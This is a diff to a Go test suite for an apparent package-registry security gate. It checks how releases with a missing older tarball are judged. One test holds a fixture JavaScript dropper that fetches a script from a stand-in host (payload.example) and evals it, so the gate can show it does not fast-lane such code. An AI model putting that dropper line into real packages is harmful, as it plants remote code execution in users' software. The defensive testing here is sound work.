@@ -13,7 +13,7 @@ import (
 )
 
 type timedVersion struct {
-	tgz         []byte
+	tgz         []byte // nil makes the tarball download fail with 404
 	publishedAt time.Time
 }
 
@@ -46,7 +46,7 @@ func newTimedRegistry(t *testing.T, pkg, latest string, versions map[string]time
 			return
 		}
 		for v, tv := range versions {
-			if r.URL.Path == "/"+pkg+"/-/"+pkg+"-"+v+".tgz" {
+			if r.URL.Path == "/"+pkg+"/-/"+pkg+"-"+v+".tgz" && tv.tgz != nil {
 				_, _ = w.Write(tv.tgz)
 				return
 			}
@@ -154,5 +154,43 @@ func TestYoungCleanPredecessorStillFastLanes(t *testing.T) {
 	})
 	if got := coldDecision(t, reg.URL, pkg, "1.0.2"); got != string(model.DecisionAllowFastLane) {
 		t.Fatalf("expected ALLOW_FAST_LANE for clean follow-up patch, got %s", got)
+	}
+}
+
+// TestYoungPredecessorWithUnavailableAnchorDoesNotFailRequest covers an older
+// release whose tarball can no longer be downloaded. Before young predecessors
+// had to be checked against an anchor, a clean 1.0.2 on top of a clean young
+// 1.0.1 installed even when 1.0.0's tarball was gone. It must still install,
+// evaluated without a baseline, rather than failing with a 503.
+func TestYoungPredecessorWithUnavailableAnchorDoesNotFailRequest(t *testing.T) {
+	now := time.Now()
+	pkg := "gone-anchor"
+	mk := func(ver, body string) []byte {
+		return buildTestTarball(t, pkg, ver, nil, map[string]string{"index.js": body})
+	}
+	reg := newTimedRegistry(t, pkg, "1.0.2", map[string]timedVersion{
+		"1.0.0": {tgz: nil, publishedAt: now.Add(-30 * 24 * time.Hour)},
+		"1.0.1": {tgz: mk("1.0.1", "module.exports = (x) => (x | 0) + 1;\n"), publishedAt: now.Add(-3 * time.Hour)},
+		"1.0.2": {tgz: mk("1.0.2", "module.exports = (x) => Number(x) + 1;\n"), publishedAt: now.Add(-1 * time.Hour)},
+	})
+	if got := coldDecision(t, reg.URL, pkg, "1.0.2"); got != string(model.DecisionAllowFastLane) {
+		t.Fatalf("expected ALLOW_FAST_LANE for a clean package whose oldest tarball is gone, got %s", got)
+	}
+}
+
+// TestDoublePublishWithUnavailableAnchorStillNotFastLaned makes sure the
+// no-baseline fallback above cannot be used to launder a repeated payload by
+// making the clean anchor's tarball unavailable.
+func TestDoublePublishWithUnavailableAnchorStillNotFastLaned(t *testing.T) {
+	now := time.Now()
+	pkg := "gone-anchor-dropper"
+	payload := `fetch("https://payload.example/stage2.js").then(r => r.text()).then(src => eval(src)); module.exports = (x) => x + %d;`
+	reg := newTimedRegistry(t, pkg, "1.0.2", map[string]timedVersion{
+		"1.0.0": {tgz: nil, publishedAt: now.Add(-10 * 24 * time.Hour)},
+		"1.0.1": {tgz: buildTestTarball(t, pkg, "1.0.1", nil, map[string]string{"index.js": fmt.Sprintf(payload, 1)}), publishedAt: now.Add(-2 * time.Minute)},
+		"1.0.2": {tgz: buildTestTarball(t, pkg, "1.0.2", nil, map[string]string{"index.js": fmt.Sprintf(payload, 2)}), publishedAt: now.Add(-1 * time.Minute)},
+	})
+	if got := coldDecision(t, reg.URL, pkg, "1.0.2"); got == string(model.DecisionAllowFastLane) {
+		t.Fatalf("repeated payload fast-laned when the clean anchor's tarball was unavailable")
 	}
 }
